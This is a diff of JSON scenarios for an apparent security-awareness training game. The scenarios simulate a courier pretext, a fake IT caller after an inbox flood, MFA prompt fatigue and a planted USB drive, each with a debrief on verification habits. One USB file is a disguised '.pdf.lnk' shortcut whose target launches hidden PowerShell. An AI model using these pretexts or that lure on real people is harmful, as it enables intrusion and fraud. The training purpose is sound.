-        "family": "physical_pretext",
-        "familyLabel": "Physical access pretexts",
-        "setting": "{{now.weekday}}, 11:00. You are near the glass door to the lift landing.",
-        "message": "A courier at the glass door has a delivery for IT.",
-        "beats": [
-          {
-            "when": "11:00",
-            "host": "lobbyDoor",
-            "medium": "DOOR_VISITOR",
-            "trigger": "Door",
-            "notification": "Someone is at the glass door to the lift landing",
-            "artifact": {
-              "from": "",
-              "replyTo": "",
-              "subject": "Delivery for IT",
-              "body": "A courier holds up a box and a delivery slip.",
-              "finePrint": "",
-              "attachment": "Delivery slip",
-              "senderPhoneOrHandle": "555-0172",
-              "senderBadge": "",
-              "transcript": []
-            },
-            "npc": {
-              "name": "Marco Vela",
-              "jobTitle": "Courier, Birchstone Logistics",
-              "appearance": "Hi-vis vest, handheld scanner, a small box marked 'Network part – fragile'.",
-              "dialogue": [],
-              "participants": []
-            },
-            "supportingData": [
-              {
-                "key": "slip",
-                "label": "Delivery slip",
-                "value": "Birchstone Logistics · INC-48213 · Deliver to: server room · Contact 555-0172"
-              },
-              {
-                "key": "verify.1",
-                "label": "Visitor log",
-                "value": "No courier or IT delivery booked today."
-              },
-              {
-                "key": "verify.2",
-                "label": "IT ticket page",
-                "value": "No ticket INC-48213."
-              }
-            ],
-            "inspect": [
-              {
-                "field": "slip",
-                "find": "server room",
-                "note": "Deliveries go to reception, never past the door."
-              },
-              {
-                "field": "slip",
-                "find": "INC-48213",
-                "note": "Check the number on the IT ticket page."
-              }
-            ],
-            "records": [
-              {
-                "app": "browser",
-                "table": "bookmarks",
-                "id": "it-tickets",
-                "title": "IT tickets",
-                "status": "Company",
-                "fields": [
-                  {
-                    "key": "url",
-                    "value": "https://support.{{org.domain}}/"
-                  }
-                ]
-              }
-            ],
-            "contacts": [
-              {
-                "name": "Service Desk",
-                "number": "555-0100"
-              },
-              {
-                "name": "Reception",
-                "number": "555-0110"
-              }
-            ],
-            "dialogue": {
-              "start": "d1",
-              "nodes": [
-                {
-                  "id": "d1",
-                  "speaker": "Marco",
-                  "text": "Hi! Delivery for IT, a replacement network part. Ticket INC-48213. They said drop it in the server room.",
-                  "replies": [
-                    {
-                      "text": "Let's take it down to reception.",
-                      "action": "walk"
-                    },
-                    {
-                      "text": "Which ticket was that again?",
-                      "next": "d2"
-                    },
-                    {
-                      "text": "Sure, come through. It's on the left.",
-                      "action": "hold"
-                    }
-                  ]
-                },
-                {
-                  "id": "d2",
-                  "speaker": "Marco",
-                  "text": "INC-48213. I've got two more drops, so if you could badge me in, I'll be two minutes.",
-                  "replies": [
-                    {
-                      "text": "I'll ring the number on your slip.",
-                      "action": "dial-slip"
-                    },
-                    {
-                      "text": "OK, follow me.",
-                      "action": "hold"
-                    },
-                    {
-                      "text": "Let's go down to reception.",
-                      "action": "walk"
-                    }
-                  ]
-                }
-              ]
-            },
-            "verify": [],
-            "actions": [
-              {
-                "id": "hold",
-                "control": "world.door.hold",
-                "arg": "",
-                "choiceKey": "a",
-                "label": "Hold the door open",
-                "lines": [
-                  "Marco: Cheers! Server room's this way, yeah?"
-                ]
-              },
-              {
-                "id": "walk",
-                "control": "world.walk.reception",
-                "arg": "",
-                "choiceKey": "b",
-                "label": "Go to reception",
-                "lines": [
-                  "Marco: Fine, but I've got two more drops."
-                ]
-              },
-              {
-                "id": "shut",
-                "control": "world.door.close",
-                "arg": "",
-                "choiceKey": "b",
-                "label": "Shut the door",
-                "lines": []
-              },
-              {
-                "id": "dial-slip",
-                "control": "phone.dial",
-                "arg": "5550172",
-                "choiceKey": "c",
-                "label": "Call 555-0172",
-                "lines": [
-                  "Dispatch: Yep, that's our driver. Just let him up, thanks."
-                ]
-              }
-            ],
-            "choices": [
-              {
-                "key": "a",
-                "text": "Hold the door and show the courier to the server closet.",
-                "reaction": ""
-              },
-              {
-                "key": "b",
-                "text": "Keep the door shut and walk them to reception.",
-                "reaction": ""
-              },
-              {
-                "key": "c",
-                "text": "Call the contact number on the delivery slip.",
-                "reaction": "Ringing…"
-              }
-            ]
-          },
-          {
-            "when": "+3m",
-            "host": "npc.approach",
-            "medium": "NPC_DIALOGUE",
-            "trigger": "Meeting",
-            "notification": "Marco catches up with you at reception",
-            "artifact": {
-              "from": "",
-              "replyTo": "",
-              "subject": "At reception",
-              "body": "Reception is busy with a visitor. Marco holds the box out to you.",
-              "finePrint": "",
-              "attachment": "",
-              "senderPhoneOrHandle": "",
-              "senderBadge": "",
-              "transcript": []
-            },
-            "npc": {
-              "name": "Marco Vela",
-              "jobTitle": "Courier, Birchstone Logistics",
-              "appearance": "Hi-vis vest, handheld scanner, a small box marked 'Network part – fragile'.",
-              "dialogue": [],
-              "participants": []
-            },
-            "supportingData": [
-              {
-                "key": "verify.1",
-                "label": "Visitor log",
-                "value": "No courier or IT delivery booked today."
-              },
-              {
-                "key": "verify.2",
-                "label": "Service desk, 555-0100",
-                "value": "No ticket INC-48213 and no part on order."
-              }
-            ],
-            "inspect": [
-              {
-                "field": "body",
-                "find": "box",
-                "note": "No ticket, no booking, and still it must reach the server closet."
-              }
-            ],
-            "records": [],
-            "contacts": [
-              {
-                "name": "Service Desk",
-                "number": "555-0100"
-              }
-            ],
-            "dialogue": {
-              "start": "r1",
-              "nodes": [
-                {
-                  "id": "r1",
-                  "speaker": "Marco",
-                  "text": "It has to be in the server room by twelve or their outage drags on. Can you sign and take it up?",
-                  "replies": [
-                    {
-                      "text": "Fine, I'll take it up myself.",
-                      "action": "carry"
-                    },
-                    {
-                      "text": "Reception will hold it for IT.",
-                      "action": "leave"
-                    },
-                    {
-                      "text": "I'll sign, and IT can collect it from me.",
-                      "action": "sign"
-                    }
-                  ]
-                }
-              ]
-            },
-            "verify": [
-              {
-                "who": "it",
-                "says": "We haven't ordered anything. Please keep the box at reception."
-              }
-            ],
-            "actions": [
-              {
-                "id": "leave",
-                "control": "world.parcel.leaveReception",
-                "arg": "",
-                "choiceKey": "a",
-                "label": "Leave at reception",
-                "lines": []
-              },
-              {
-                "id": "back",
-                "control": "world.walk.away",
-                "arg": "",
-                "choiceKey": "a",
-                "label": "Head back upstairs",
-                "lines": []
-              },
-              {
-                "id": "carry",
-                "control": "world.parcel.carryIt",
-                "arg": "",
-                "choiceKey": "b",
-                "label": "Carry it upstairs myself",
-                "lines": []
-              },
-              {
-                "id": "sign",
-                "control": "world.parcel.sign",
-                "arg": "",
-                "choiceKey": "c",
-                "label": "Sign and keep it for IT",
-                "lines": []
-              }
-            ],
-            "choices": [
-              {
-                "key": "a",
-                "text": "Leave it at reception and head back up.",
-                "reaction": ""
-              },
-              {
-                "key": "b",
-                "text": "Carry the parcel up to the server closet myself.",
-                "reaction": ""
-              },
-              {
-                "key": "c",
-                "text": "Sign for it and keep it at my desk for IT.",
-                "reaction": ""
-              }
-            ],
-            "condition": "beat1 == b"
-          }
-        ]
-      }
-    },
-    {
-      "eventId": "general-inbox-flood-it-call",
-      "slot": "C",
-      "record": {
-        "id": "general-inbox-flood-it-call",
-        "isAttack": true,
-        "difficulty": "high",
-        "title": "The flood and the helper",
-        "debrief": "Tell: none on the call itself; the caller ID and story were right. Lever: helpfulness. Habit: hang up and dial the service desk yourself before any remote session. Real case: Storm-1811 flooded inboxes, then posed as IT to get Quick Assist access (Microsoft, 2024).",
-        "family": "remote_access_vishing",
-        "familyLabel": "Remote access by phone",
-        "setting": "{{now.weekday}}, 11:15. Your inbox starts filling faster than you can read.",
-        "message": "Your inbox fills with sign-up emails, then IT calls.",
-        "beats": [
-          {
-            "when": "11:15",
-            "host": "pc.mail",
-            "medium": "PC_EMAIL",
-            "trigger": "Computer",
-            "notification": "214 new messages",
-            "artifact": {
-              "from": "Various senders",
-              "replyTo": "",
-              "subject": "Please confirm your subscription (and 213 more)",
-              "body": "Sign-up confirmations from newsletters, shops and webinars keep arriving every few seconds. Your manager's 1:1 agenda is somewhere in there.",
-              "finePrint": "",
-              "attachment": "",
-              "senderPhoneOrHandle": "",
-              "senderBadge": "",
-              "transcript": []
-            },
-            "npc": {
-              "name": "",
-              "jobTitle": "",
-              "appearance": "",
-              "dialogue": [],
-              "participants": []
-            },
-            "supportingData": [
-              {
-                "key": "count",
-                "label": "Messages since 11:08",
-                "value": "214 and rising"
-              },
-              {
-                "key": "verify.1",
-                "label": "IT ticket page",
-                "value": "Raise a ticket for mail floods. Your ticket number appears here."
-              },
-              {
-                "key": "verify.2",
-                "label": "Chat with {{people.manager.first_name}}",
-                "value": "{{people.manager.first_name}}: Mine's fine. Log it with IT."
-              }
-            ],
-            "inspect": [
-              {
-                "field": "from",
-                "find": "Various senders",
-                "note": "Real sign-ups from many sites at once: someone signed you up."
-              }
-            ],
-            "records": [
-              {
-                "app": "browser",
-                "table": "bookmarks",
-                "id": "it-tickets",
-                "title": "IT tickets",
-                "status": "Company",
-                "fields": [
-                  {
-                    "key": "url",
-                    "value": "https://support.{{org.domain}}/"
-                  }
-                ]
-              },
-              {
-                "app": "work",
-                "table": "tickets",
-                "id": "new-ticket",
-                "title": "New service desk ticket",
-                "status": "Draft",
-                "fields": [],
-                "actions": [
-                  {
-                    "key": "submit",
-                    "value": "Raise ticket"
-                  }
-                ]
-              }
-            ],
-            "contacts": [],
-            "verify": [],
-            "actions": [
-              {
-                "id": "junk",
-                "control": "mail.junk",
-                "arg": "all",
-                "choiceKey": "a",
-                "label": "Send all to Junk",
-                "lines": []
-              },
-              {
-                "id": "unsub",
-                "control": "mail.link.click",
-                "arg": "unsubscribe",
-                "choiceKey": "b",
-                "label": "Unsubscribe",
-                "lines": []
-              },
-              {
-                "id": "report",
-                "control": "mail.report",
-                "arg": "",
-                "choiceKey": "c",
-                "label": "Report",
-                "lines": []
-              },
-              {
-                "id": "ticket",
-                "control": "work.action",
-                "arg": "new-ticket.submit",
-                "choiceKey": "c",
-                "label": "Raise ticket",
-                "lines": []
-              }
-            ],
-            "choices": [
-              {
-                "key": "a",
-                "text": "Make a rule that moves every new message to Junk.",
-                "reaction": ""
-              },
-              {
-                "key": "b",
-                "text": "Click unsubscribe in each message.",
-                "reaction": ""
-              },
-              {
-                "key": "c",
-                "text": "Report it and raise an IT ticket.",
+                "text": "Leave It & Report",
                 "reaction": ""
               }
             ]
           },
           {
-            "when": "11:22",
-            "host": "deskPhone",
-            "medium": "PHONE_CALL",
-            "trigger": "Phone",
-            "notification": "Incoming call: IT Service Desk",
-            "artifact": {
-              "from": "IT Service Desk",
-              "replyTo": "",
-              "subject": "",
-              "body": "",
-              "finePrint": "",
-              "attachment": "",
-              "senderPhoneOrHandle": "555-0100",
-              "senderBadge": "",
-              "transcript": []
-            },
-            "npc": {
-              "name": "Owen Pike",
-              "jobTitle": "IT Service Desk (as introduced)",
-              "appearance": "Calm and friendly.",
-              "dialogue": [],
-              "participants": []
-            },
-            "supportingData": [
-              {
-                "key": "caller",
-                "label": "Caller ID",
-                "value": "IT Service Desk · 555-0100"
-              },
-              {
-                "key": "verify.1",
-                "label": "IT ticket page",
-                "value": "INC-48302: mail flood. Assigned: Service Desk queue.",
-                "condition": "beat1 == c"
-              },
-              {
-                "key": "verify.1.noTicket",
-                "label": "IT ticket page",
-                "value": "No tickets from you today.",
-                "condition": "beat1 != c"
-              },
-              {
-                "key": "verify.2",
-                "label": "Service desk, 555-0100 (you dial)",
-                "value": "Nobody here called you. There's no Owen on the desk."
-              }
-            ],
-            "inspect": [],
-            "records": [],
-            "contacts": [
-              {
-                "name": "Service Desk",
-                "number": "555-0100"
-              }
-            ],
-            "dialogue": {
-              "start": "o1",
-              "nodes": [
-                {
-                  "id": "o1",
-                  "speaker": "Owen",
-                  "text": "Hi {{player.first_name}}, Owen from the service desk. We've seen a mail flood on your account and I'm on it.",
-                  "replies": [
-                    {
-                      "text": "What's your direct line, to check?",
-                      "next": "o4"
-                    },
-                    {
-                      "text": "I'll hang up and ring the desk.",
-                      "action": "hangup"
-                    },
-                    {
-                      "text": "Thanks! What do you need from me?",
-                      "next": "o2"
-                    }
-                  ]
-                },
-                {
-                  "id": "o2",
-                  "speaker": "Owen",
-                  "text": "I'll clear it remotely. Open Remote Assist from the Start menu and enter the code I give you: 482 913.",
-                  "replies": [
-                    {
-                      "text": "I'll call the desk myself.",
-                      "action": "hangup"
-                    },
-                    {
-                      "text": "OK, opening it now.",
-                      "action": "allow"
-                    },
-                    {
-                      "text": "Which ticket is this about?",
-                      "next": "o3"
-                    }
-                  ]
-                },
-                {
-                  "id": "o3",
-                  "speaker": "Owen",
-                  "text": "It's in the Service Desk queue; I picked it up from the flood alerts. Ring the desk if you'd like to check.",
-                  "replies": [
-                    {
-                      "text": "Fine, go ahead.",
-                      "action": "allow"
-                    },
-                    {
-                      "text": "Give me your direct line; I'll call back.",
-                      "next": "o4"
-                    },
-                    {
-                      "text": "I'll ring the desk and ask for you.",
-                      "action": "hangup"
-                    }
-                  ]
-                },
-                {
-                  "id": "o4",
-                  "speaker": "Owen",
-                  "text": "Sure, 555-0167, I'm at my desk.",
-                  "replies": [
-                    {
-                      "text": "I'll ring the main desk.",
-                      "action": "hangup"
-                    },
-                    {
-                      "text": "OK, calling you on that now.",
-                      "action": "dial-owen"
-                    },
-                    {
-                      "text": "Actually, go ahead now.",
-                      "action": "allow"
-                    }
-                  ]
-                }
-              ]
-            },
-            "verify": [
-              {
-                "who": "it",
-                "says": "That wasn't us. Don't enter a code a caller gives you; we'll warn the floor."
-              }
-            ],
-            "actions": [
-              {
-                "id": "allow",
-                "control": "assist.allow",
-                "arg": "",
-                "choiceKey": "a",
-                "label": "Enter Owen's code",
-                "lines": [
-                  "Owen: Got it, connecting now."
-                ]
-              },
-              {
-                "id": "hangup",
-                "control": "phone.hangup",
-                "arg": "",
-                "choiceKey": "b",
-                "label": "Hang up",
-                "lines": []
-              },
-              {
-                "id": "chat-desk",
-                "control": "chat.reply.send",
-                "arg": "thread:service-desk",
-                "choiceKey": "b",
-                "label": "Was that you?",
-                "lines": []
-              },
-              {
-                "id": "dial-owen",
-                "control": "phone.dial",
-                "arg": "5550167",
-                "choiceKey": "c",
-                "label": "Call 555-0167",
-                "lines": [
-                  "Owen: Owen here. Ready to enter that code?"
-                ]
-              }
-            ],
-            "choices": [
-              {
-                "key": "a",
-                "text": "Open the remote tool and enter Owen's code.",
-                "reaction": ""
-              },
-              {
-                "key": "b",
-                "text": "Hang up and tell the real desk in chat.",
-                "reaction": ""
-              },
-              {
-                "key": "c",
-                "text": "Call back the direct line Owen gave to check.",
-                "reaction": ""
-              }
-            ],
-            "condition": "beat1 == a || beat1 == b || beat1 == c"
-          }
-        ]
-      }
-    },
-    {
-      "eventId": "universal-calendar-invite-lure-twin",
-      "slot": null,
-      "record": {
-        "id": "universal-calendar-invite-lure-twin",
-        "isAttack": false,
-        "difficulty": "medium",
-        "title": "The briefing in five minutes",
-        "debrief": "Real: a {{org.domain}} organizer, a meet.{{org.domain}} link, and the briefing in HR's calendar. Habit: check the organizer, then join, as you did.",
-        "family": "credential_phishing",
-        "familyLabel": "Legitimate look-alike",
-        "setting": "{{now.weekday}}, 11:30. You're between tasks.",
-        "message": "A confidential briefing about your team appears in your calendar.",
-        "beats": [
-          {
-            "when": "11:30",
-            "host": "pc.mail",
-            "medium": "PC_EMAIL",
-            "trigger": "Computer",
-            "notification": "Invitation: Team changes briefing (confidential), 11:35",
-            "artifact": {
-              "from": "{{people.hr_partner.full_name}}",
-              "replyTo": "",
-              "subject": "Team changes briefing (confidential)",
-              "body": "Short briefing on changes to your team before the wider announcement. Please read the pack before we start.\n\n[Open briefing pack]   [Accept]   [Decline]",
-              "finePrint": "",
-              "attachment": "",
-              "senderPhoneOrHandle": "",
-              "senderBadge": "",
-              "transcript": []
-            },
-            "npc": {
-              "name": "",
-              "jobTitle": "",
-              "appearance": "",
-              "dialogue": [],
-              "participants": []
-            },
-            "supportingData": [
-              {
-                "key": "invite.start",
-                "label": "Start",
-                "value": "11:35"
-              },
-              {
-                "key": "invite.end",
-                "label": "End",
-                "value": "11:55"
-              },
-              {
-                "key": "invite.organizer",
-                "label": "Organizer",
-                "value": "{{people.hr_partner.email_local}}@{{org.domain}}"
-              },
-              {
-                "key": "invite.joinUrl",
-                "label": "Pack and join link",
-                "value": "https://meet.{{org.domain}}/team-briefing"
-              },
-              {
-                "key": "verify.1",
-                "label": "Your calendar and HR's",
-                "value": "11:35 · Team changes briefing, HR."
-              },
-              {
-                "key": "verify.2",
-                "label": "Chat with {{people.hr_partner.first_name}}",
-                "value": "{{people.hr_partner.first_name}}: Yes, join at 2, it's short."
-              }
-            ],
-            "inspect": [
-              {
-                "field": "invite.organizer",
-                "find": "{{org.domain}}",
-                "note": "The company's own domain."
-              }
-            ],
-            "records": [],
-            "contacts": [],
-            "verify": [
-              {
-                "who": "it",
-                "says": "That's HR's invite. Join it."
-              }
-            ],
-            "actions": [
-              {
-                "id": "join",
-                "control": "calendar.join",
-                "arg": "",
-                "choiceKey": "a",
-                "label": "Join",
-                "lines": []
-              },
-              {
-                "id": "tell-hr",
-                "control": "chat.reply.send",
-                "arg": "thread:hr",
-                "choiceKey": "a",
-                "label": "Joining now",
-                "lines": []
-              },
-              {
-                "id": "report",
-                "control": "calendar.report",
-                "arg": "",
-                "choiceKey": "b",
-                "label": "Report to IT",
-                "lines": []
-              }
-            ],
-            "choices": [
-              {
-                "key": "a",
-                "text": "Join and tell HR you're on.",
-                "reaction": ""
-              },
-              {
-                "key": "b",
-                "text": "Report the invite to IT to be safe.",
-                "reaction": ""
-              }
-            ]
-          }
-        ]
-      }
-    },
-    {
-      "eventId": "general-admin-pc-alert",
-      "slot": "F",
-      "record": {
-        "id": "general-admin-pc-alert",
-        "isAttack": true,
-        "difficulty": "high",
-        "title": "The morning catches up",
-        "debrief": "Tell: a second sign-in prompt or a new file you didn't start, after an earlier slip. Lever: habit. Habit: deny prompts you didn't start, leave unknown drives alone and call the service desk. Real case: Uber's 2022 breach began with repeated MFA prompts and a message posing as IT.",
-        "family": "credential_reuse",
-        "familyLabel": "Credential reuse and follow-up",
-        "setting": "{{now.weekday}}, 11:40. You are back at your desk before lunch.",
-        "message": "A notice arrives just before lunch.",
-        "beats": [
-          {
-            "when": "11:40",
-            "host": "mobile.sms",
-            "medium": "SMS",
-            "trigger": "Phone",
-            "notification": "Sign-in request — {{org.name}}",
-            "artifact": {
-              "from": "Sign-in app",
-              "replyTo": "",
-              "subject": "",
-              "body": "Sign-in request\n{{org.name}}\nLocation: {{org.office_city}}\nTime: 11:40\n\n[Approve]   [Deny]",
-              "finePrint": "At 11:39 the timesheet app asked you to sign in again. You approved that prompt and you're in.",
-              "attachment": "",
-              "senderPhoneOrHandle": "",
-              "senderBadge": "",
-              "transcript": []
-            },
-            "npc": {
-              "name": "",
-              "jobTitle": "",
-              "appearance": "",
-              "dialogue": [],
-              "participants": []
-            },
-            "supportingData": [
-              {
-                "key": "prompt",
-                "label": "Sign-in request",
-                "value": "{{org.name}} · {{org.office_city}} · 11:40"
-              },
-              {
-                "key": "verify.1",
-                "label": "Timesheet app",
-                "value": "Signed in at 11:39."
-              },
-              {
-                "key": "verify.2",
-                "label": "Service desk, 555-0100 (you dial)",
-                "value": "We see a sign-in with your password from a home internet line at 11:40. That's not you."
-              }
-            ],
-            "inspect": [
-              {
-                "field": "prompt",
-                "find": "11:40",
-                "note": "A second prompt, a minute after the one you approved."
-              }
-            ],
-            "records": [],
-            "contacts": [
-              {
-                "name": "Service Desk",
-                "number": "555-0100"
-              }
-            ],
-            "verify": [],
-            "actions": [
-              {
-                "id": "approve",
-                "control": "mfa.approve",
-                "arg": "",
-                "choiceKey": "a",
-                "label": "Approve",
-                "lines": []
-              },
-              {
-                "id": "team",
-                "control": "chat.reply.send",
-                "arg": "thread:team",
-                "choiceKey": "b",
-                "label": "Anyone else getting double prompts?",
-                "lines": []
-              },
-              {
-                "id": "deny",
-                "control": "mfa.deny",
-                "arg": "",
-                "choiceKey": "c",
-                "label": "Deny",
-                "lines": []
-              },
-              {
-                "id": "chat-desk",
-                "control": "chat.reply.send",
-                "arg": "thread:service-desk",
-                "choiceKey": "c",
-                "label": "I got a prompt I didn't start",
-                "lines": []
-              }
-            ],
-            "choices": [
-              {
-                "key": "a",
-                "text": "Approve this one too; it's the timesheet again.",
-                "reaction": ""
-              },
-              {
-                "key": "b",
-                "text": "Ask the team chat if anyone else got a second prompt.",
-                "reaction": "Sent."
-              },
-              {
-                "key": "c",
-                "text": "Deny it and tell the service desk in chat.",
-                "reaction": ""
-              }
-            ],
-            "condition": "l1.A4 == b"
-          },
-          {
-            "when": "11:40",
+            "when": "09:35",
             "host": "pc.files",
             "medium": "PC_FILES",
             "trigger": "Computer",
-            "notification": "{{org.name}} Endpoint Protection — 1 item from drive E: was quarantined",
+            "notification": "USB drive (E:) · HR_PAYROLL_Q4",
+            "condition": "beat1 == a",
             "artifact": {
               "from": "",
               "replyTo": "",
-              "subject": "Drive E: (Salary review)",
-              "body": "The drive you plugged in earlier is still connected. A new file has appeared next to the salary sheet.",
+              "subject": "Drive E: (HR_PAYROLL_Q4)",
+              "body": "Drive from unknown manufacturer · Volume label: HR_PAYROLL_Q4 · Last modified: Today 6:14 AM",
               "finePrint": "",
               "attachment": "",
               "senderPhoneOrHandle": "",
@@ -2611,136 +1196,247 @@
               "dialogue": [],
               "participants": []
             },
-            "supportingData": [
-              {
-                "key": "file.type",
-                "label": "Type",
-                "value": "Shortcut (.lnk), 2 KB"
-              },
-              {
-                "key": "file.target",
-                "label": "Target",
-                "value": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -w hidden …"
-              },
-              {
-                "key": "verify.1",
-                "label": "{{org.name}} protection history",
-                "value": "Quarantined: update.vbs from E:, 10:31. One process still active."
-              },
-              {
-                "key": "verify.2",
-                "label": "Service desk, 555-0100",
-                "value": "We see your PC calling out since 10:31. Leave it on; we're isolating it."
-              }
-            ],
-            "inspect": [
-              {
-                "field": "file.type",
-                "find": "Shortcut",
-                "note": "Not a PDF: a shortcut that runs a program."
-              }
-            ],
-            "records": [],
-            "contacts": [
-              {
-                "name": "Service Desk",
-                "number": "555-0100"
-              }
-            ],
             "files": [
               {
-                "name": "Salary review.xlsx",
-                "size": "18 KB",
+                "name": "Salary Review 2025 - final.xlsx",
+                "size": "4.2 MB",
                 "folder": "E:/",
                 "kind": "file"
               },
               {
-                "name": "Salary review (safe copy).pdf.lnk",
-                "size": "2 KB",
+                "name": "Teams meeting notes - Q4 planning.docx",
+                "size": "1.7 MB",
+                "folder": "E:/",
+                "kind": "file"
+              },
+              {
+                "name": "HR contact list.pdf.lnk",
+                "size": "8 KB",
                 "folder": "E:/",
                 "kind": "shortcut"
+              },
+              {
+                "name": "README - payroll export.txt",
+                "size": "3 KB",
+                "folder": "E:/",
+                "kind": "file"
               }
             ],
-            "verify": [],
+            "supportingData": [
+              {
+                "key": "file.drive",
+                "label": "Drive",
+                "value": "Drive from unknown manufacturer · Volume label: HR_PAYROLL_Q4 · Last modified: Today 6:14 AM"
+              }
+            ],
+            "inspect": [
+              {
+                "field": "file.drive"
+              }
+            ],
             "actions": [
               {
-                "id": "eject",
+                "id": "files-open-0",
+                "control": "files.open",
+                "arg": "Salary Review 2025 - final.xlsx",
+                "choiceKey": "a",
+                "label": "Open Salary Review 2025 - final.xlsx",
+                "lines": []
+              },
+              {
+                "id": "files-open-1",
+                "control": "files.open",
+                "arg": "Teams meeting notes - Q4 planning.docx",
+                "choiceKey": "a",
+                "label": "Open Teams meeting notes - Q4 planning.docx",
+                "lines": []
+              },
+              {
+                "id": "files-open-2",
+                "control": "files.open",
+                "arg": "HR contact list.pdf.lnk",
+                "choiceKey": "a",
+                "label": "Open HR contact list.pdf.lnk",
+                "lines": []
+              },
+              {
+                "id": "files-open-3",
+                "control": "files.open",
+                "arg": "README - payroll export.txt",
+                "choiceKey": "c",
+                "label": "Open README - payroll export.txt",
+                "lines": []
+              },
+              {
+                "id": "files-eject-4",
                 "control": "files.eject",
                 "arg": "",
-                "choiceKey": "a",
-                "label": "Eject drive",
-                "lines": []
-              },
-              {
-                "id": "report-file",
-                "control": "files.report",
-                "arg": "Salary review (safe copy).pdf.lnk",
-                "choiceKey": "a",
-                "label": "Report file",
-                "lines": []
-              },
-              {
-                "id": "open",
-                "control": "files.open",
-                "arg": "Salary review (safe copy).pdf.lnk",
                 "choiceKey": "b",
-                "label": "Open safe copy",
+                "label": "⏏ Eject Drive Without Opening",
                 "lines": []
               },
               {
-                "id": "delete",
-                "control": "files.delete",
-                "arg": "Salary review (safe copy).pdf.lnk",
-                "choiceKey": "c",
-                "label": "Delete file",
+                "id": "files-report-5",
+                "control": "files.report",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "📋 Report to IT",
                 "lines": []
               }
             ],
             "choices": [
               {
                 "key": "a",
-                "text": "Eject the drive and report the file.",
-                "reaction": ""
-              },
-              {
-                "key": "b",
-                "text": "Open the 'safe copy' to see the salary file.",
+                "text": "Open Salary Review 2025 - final.xlsx / Open Teams meeting notes - Q4 planning.docx / Open HR contact list.pdf.lnk",
                 "reaction": ""
               },
               {
                 "key": "c",
-                "text": "Delete the new file and carry on.",
+                "text": "Open README - payroll export.txt",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "⏏ Eject Drive Without Opening / 📋 Report to IT",
                 "reaction": ""
               }
-            ],
-            "condition": "l1.D == a && l1.A4 != b"
+            ]
           }
-        ]
-      },
-      "otherwise": {
-        "id": "general-admin-pc-alert-twin",
-        "isAttack": false,
-        "difficulty": "high",
-        "title": "The planned sign-in change",
-        "debrief": "Real: the notice came from {{org.domain}}, matched CHG-1180 on the IT page, and asked nothing today. Habit: check the IT page and plan for it, as you did.",
-        "family": "credential_reuse",
-        "familyLabel": "Legitimate look-alike",
-        "setting": "{{now.weekday}}, 11:40. You are back at your desk before lunch.",
-        "message": "A notice arrives just before lunch.",
+        ],
+        "gradeAllBeats": true
+      }
+    },
+    {
+      "eventId": "l1main-courier-door",
+      "slot": "E",
+      "record": {
+        "id": "l1main-courier-door",
+        "isAttack": true,
+        "difficulty": "medium",
+        "title": "Courier at the door",
+        "family": "physical_pretext",
+        "familyLabel": "Physical access pretexts",
+        "debrief": "An unverified visitor asking for the server room is the attack. The DHL uniform was purchased online for £40. The 'compatibility check' was cover for installing a network tap. Legitimate couriers deliver to reception; they never need access to server rooms or network equipment. Always verify with reception/security before allowing access to sensitive areas.",
+        "setting": "Unexpected delivery. The courier has an unusual request after you sign. What do you do?",
+        "message": "Unexpected delivery. The courier has an unusual request after you sign. What do you do?",
         "beats": [
           {
-            "when": "11:40",
-            "host": "pc.mail",
-            "medium": "PC_EMAIL",
-            "trigger": "Computer",
-            "notification": "{{org.name}} IT Security — Invitation: New sign-in app tomorrow (CHG-1180)",
+            "when": "09:41",
+            "host": "lobbyDoor",
+            "medium": "DOOR_VISITOR",
+            "trigger": "Door",
+            "notification": "Delivery for this address",
             "artifact": {
-              "from": "{{org.name}} IT Security <security@{{org.domain}}>",
+              "from": "",
               "replyTo": "",
-              "subject": "Invitation: New sign-in app tomorrow (CHG-1180)",
-              "body": "Hi {{player.first_name}},\n\nTomorrow at 18:00 we move sign-in to the new app (CHG-1180). You'll sign in once and see one prompt you started yourself. Approve only if the number matches your screen. Nothing to do today.\n\n{{org.name}} IT Security",
+              "subject": "Delivery for this address",
+              "body": "DHL Express Delivery · Server Components — Handle with care",
               "finePrint": "",
-              "attachment": "invite.ics",
+              "attachment": "",
+              "senderPhoneOrHandle": "",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "Courier",
+              "jobTitle": "DHL Express",
+              "appearance": "",
+              "dialogue": [],
+              "participants": []
+            },
+            "dialogue": {
+              "start": "c1",
+              "nodes": [
+                {
+                  "id": "c1",
+                  "speaker": "Courier",
+                  "text": "DHL Express, delivery for the office. I have a package for your IT department.",
+                  "replies": [
+                    {
+                      "text": "Sign for Delivery",
+                      "next": "c2"
+                    }
+                  ]
+                },
+                {
+                  "id": "c2",
+                  "speaker": "Courier",
+                  "text": "Thanks. Also — I need to quickly check a few network ports in your server room to confirm this hardware will be compatible. Only takes 2 minutes.",
+                  "replies": [
+                    {
+                      "text": "Sure, come in →",
+                      "action": "world-door-hold-0"
+                    },
+                    {
+                      "text": "Wait here, I'll get security",
+                      "action": "world-walk-reception-1"
+                    }
+                  ]
+                }
+              ]
+            },
+            "actions": [
+              {
+                "id": "world-door-hold-0",
+                "control": "world.door.hold",
+                "arg": "",
+                "choiceKey": "a",
+                "label": "Sure, come in →",
+                "lines": []
+              },
+              {
+                "id": "world-walk-reception-1",
+                "control": "world.walk.reception",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Wait here, I'll get security",
+                "lines": []
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Sure, come in →",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Wait here, I'll get security",
+                "reaction": ""
+              }
+            ]
+          }
+        ],
+        "gradeAllBeats": false
+      }
+    },
+    {
+      "eventId": "l1main-admin-process",
+      "slot": "F",
+      "record": {
+        "id": "l1main-admin-process",
+        "isAttack": true,
+        "difficulty": "high",
+        "title": "Unknown process on the admin PC",
+        "family": "malware_incident",
+        "familyLabel": "Malware incident",
+        "debrief": "Ignoring it lets malware run: within minutes it exfiltrates contacts, installs a keylogger and joins a botnet. Killing processes doesn't remove malware; it restarts on the next reboot via registry persistence. Isolate the machine from the network AND involve the IT/security team immediately.",
+        "setting": "Back at your workstation, Task Manager shows svch0st.exe — with a zero — running from a temp folder under wscript.exe. It started 4 minutes ago. You remember the USB from earlier.",
+        "message": "An unknown process is running on your PC. The USB from earlier may have been a trap.",
+        "beats": [
+          {
+            "when": "09:47",
+            "host": "pc.popup",
